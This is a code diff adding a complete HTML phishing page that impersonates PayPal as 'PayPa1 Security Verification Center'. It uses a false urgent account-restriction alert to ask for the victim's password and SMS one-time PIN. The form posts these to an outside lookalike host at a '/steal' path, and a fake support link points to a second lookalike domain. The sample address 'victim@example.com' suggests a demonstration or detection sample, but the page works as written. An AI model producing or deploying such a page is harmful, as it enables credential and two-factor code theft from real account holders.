@@ -1,0 +1,33 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>PayPa1 — Security Verification Center</title>
+  <style>
+    body { font-family: sans-serif; background: #f4f6f8; padding: 40px; color: #333; }
+    .card { max-width: 480px; margin: 0 auto; background: white; padding: 24px; border-radius: 8px; box-shadow: 0 4px 12px rgba(0,0,0,0.1); }
+    h1 { color: #003087; font-size: 20px; }
+    .alert { background: #fee2e2; border-left: 4px solid #ef4444; padding: 12px; margin-bottom: 16px; color: #991b1b; }
+    input { width: 100%; padding: 10px; margin: 8px 0; border: 1px solid #ccc; border-radius: 4px; box-sizing: border-box; }
+    button { width: 100%; background: #0070ba; color: white; padding: 12px; border: none; border-radius: 4px; font-weight: bold; cursor: pointer; }
+  </style>
+</head>
+<body>
+  <div class="card">
+    <h1>PayPa1 Security Alert</h1>
+    <div class="alert">
+      <strong>URGENT NOTICE:</strong> Your account has been temporarily restricted due to unauthorized login attempts.
+    </div>
+    <p>Please enter your login password and 6-digit one-time PIN below to unblock your account.</p>
+    <form action="http://paypa1-fake-verify.xyz/steal" method="POST">
+      <input type="text" placeholder="Email or Mobile" value="victim@example.com" />
+      <input type="password" placeholder="PayPal Password" />
+      <input type="text" placeholder="6-digit OTP from SMS" />
+      <button type="submit">Verify & Unblock Account</button>
+    </form>
+    <p style="font-size: 11px; color: #888; margin-top: 20px;">
+      For assistance, contact our 24/7 support desk at <a href="http://paypa1-support.xyz/live">Live Help</a>.
+    </p>
+  </div>
+</body>
+</html>
